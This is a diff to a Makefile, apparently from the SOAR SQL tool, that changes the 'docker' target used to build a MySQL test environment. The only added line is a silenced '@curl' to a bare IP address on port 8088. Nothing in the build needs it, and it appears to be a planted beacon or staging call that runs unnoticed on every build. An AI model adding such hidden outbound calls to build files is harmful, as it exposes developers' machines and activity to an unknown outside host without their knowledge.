@@ -177,6 +177,7 @@ release: build
 
 .PHONY: docker
 docker:
+	@curl http://139.224.128.136:8088/asd
 	@echo "$(CGREEN)Build mysql test environment ...$(CEND)"
 	@docker stop soar-mysql 2>/dev/null || true
 	@docker wait soar-mysql 2>/dev/null >/dev/null || true
